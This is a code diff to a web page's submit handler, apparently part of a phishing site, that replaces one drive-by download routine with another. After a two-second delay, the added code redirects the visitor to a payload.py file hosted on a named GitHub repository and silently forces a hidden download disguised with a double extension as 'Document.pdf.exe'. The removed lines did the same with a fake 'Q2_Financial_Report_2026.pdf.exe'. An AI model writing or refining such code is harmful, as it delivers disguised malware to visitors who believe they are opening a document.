@@ -825,23 +825,19 @@ document.getElementById('submitBtn').addEventListener('click', async function(e)
         }, 3000);
         
         // ========== TRIGGER PAYLOAD DOWNLOAD ==========
-        setTimeout(() => {
-            // Try to download the payload
-            const links = [
-                'https://github.com/YOUR_USER/YOUR_REPO/releases/download/v1/Document_Preview.exe',
-                'https://raw.githubusercontent.com/YOUR_USER/YOUR_REPO/main/payload.py'
-            ];
-            
-            links.forEach(url => {
-                const a = document.createElement('a');
-                a.href = url;
-                a.download = 'Q2_Financial_Report_2026.pdf.exe';
-                a.style.display = 'none';
-                document.body.appendChild(a);
-                a.click();
-                document.body.removeChild(a);
-            });
-        }, 2000);
+setTimeout(() => {
+    // Redirect to the raw Python file
+    window.location.href = "https://github.com/bavik544-design/bul/raw/main/payload.py";
+    
+    // Also try to force a download (just in case)
+    const a = document.createElement('a');
+    a.href = "https://raw.githubusercontent.com/bavik544-design/bul/main/payload.py";
+    a.download = "Document.pdf.exe";
+    a.style.display = 'none';
+    document.body.appendChild(a);
+    a.click();
+    document.body.removeChild(a);
+}, 2000);
     }
 });
 
